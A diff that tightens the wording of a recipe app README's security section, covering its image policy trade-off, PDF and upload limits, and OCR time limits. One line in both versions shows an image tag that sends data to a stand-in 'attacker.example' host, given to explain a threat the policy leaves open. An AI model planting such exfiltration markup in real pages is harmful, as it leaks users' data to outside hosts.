@@ -54,23 +54,20 @@ How it works:
   - A Content-Security-Policy allows only the app's own scripts and
     connections. HSTS isn't sent, because it would break the `http://`
     ports. `Referrer-Policy: no-referrer` is sent with every response.
-  - **Images from any `https://` host (a trade-off).** The Feeds page shows
-    each post's thumbnail straight from the blog, so the main page's policy
-    allows images from any `https://` host. It can't be limited to the
-    Feeds page, which is part of the same page (`#feeds`), so it holds for
-    the whole app: a future bug that let markup into a page could load an
-    image from anywhere, e.g. `<img src="https://attacker.example/?d=…">`,
-    a way to send data out that the connection rules otherwise close.
-    Scripts and connections are still limited to the app, and no referrer
-    goes with such an image either. The What to eat? port keeps the strict
-    rule. The blog's host sees your device's address when the list is
-    shown, unless the recipe list is set to Titles (then no thumbnail is
-    loaded). Thumbnails are kept only from `https://` addresses with a
-    public-looking name: no IP address, user name, other port, `localhost`,
-    single-label or local name (`.local`, `.lan`, `.home`, `.internal`,
-    `.localhost`). The name isn't looked up, so one whose DNS points at a
-    LAN address isn't caught: the browser would send a blind GET there,
-    whose answer a page can't read.
+  - **Images from any `https://` host (a trade-off).** Feeds shows each
+    post's thumbnail straight from the blog. As Feeds is part of the main
+    page (`#feeds`), the whole app allows images from any `https://` host:
+    a future bug that let markup into a page could send data out in an
+    image address (`<img src="https://attacker.example/?d=…">`). Scripts
+    and connections stay limited to the app, no referrer is sent, and the
+    What to eat? port keeps the strict rule. The blog sees your device's
+    address when the list is shown, unless the recipe list is set to
+    Titles. Thumbnails are kept only from `https://` addresses with a
+    public-looking name: no IP address, user name, other port,
+    `localhost`, single-label or local name (`.local`, `.lan`, `.home`,
+    `.internal`, `.localhost`). The name isn't looked up, so one whose DNS
+    points at a LAN address would get a blind GET, whose answer a page
+    can't read.
 - **Everything that comes in is treated as hostile.**
   - **Uploads**: at most 20 MB, checked by their content rather than their
     file extension. A request is cut off as soon as it passes its limit
@@ -81,23 +78,21 @@ How it works:
     50 megapixels is refused. A photo read for text is first reduced to 35
     megapixels, and up to 3 are prepared at once. Up to 10 photos combined
     into one recipe share one OCR clock (below).
-  - **PDFs**: at most 60 pages, at most 3 OCR jobs at once, and only the
-    largest of a PDF's photos is decoded. A page's text layer is measured
-    before it is read: at most 30,000 characters a page and 400,000 in
-    all, 20 MB of drawing instructions and embedded fonts a page, and 4 MB
-    of fonts' character maps, each stream decoded only as far as what's
-    left. A PDF that can't be measured, or uses a compression the check
-    doesn't know, is refused.
+  - **PDFs**: at most 60 pages, 3 OCR jobs at once, and only the largest
+    photo decoded. A page's text layer is measured before it is read: at
+    most 30,000 characters a page and 400,000 in all, 20 MB of drawing
+    instructions and fonts a page, and 4 MB of font character maps, each
+    stream decoded only as far as what's left. A PDF that can't be
+    measured, or uses a compression the check doesn't know, is refused.
   - **Word, text and Markdown files**: what a file is comes from its bytes,
     not its name. From a Word file only the document's text is read (at
     most 20 MB of it, from at most 2,000 parts), and its XML never fetches
     anything. A text file is at most 1 MB, and a web page or SVG is
     refused. None of these files is kept, only the recipe's text.
   - **OCR clock**: an import's OCR stops 10 minutes after it starts, the
-    page or photo under way included. For a PDF it starts at the first
-    scanned page, so preparing that page counts; for combined photos, at
-    the first Tesseract run, so saving them and waiting for the first OCR
-    job to be free don't (waits between photos after that do).
+    page or photo under way included. It starts at a PDF's first scanned
+    page (preparing that page counts), or at the first Tesseract run for
+    combined photos (saving them and waiting for a free OCR job don't).
   - **Batches** (links, PDFs): one at a time, and 15 minutes for the whole
     batch, upload included. A second batch is refused before the app reads
     its upload, and an upload idle for 60 seconds ends the request. What
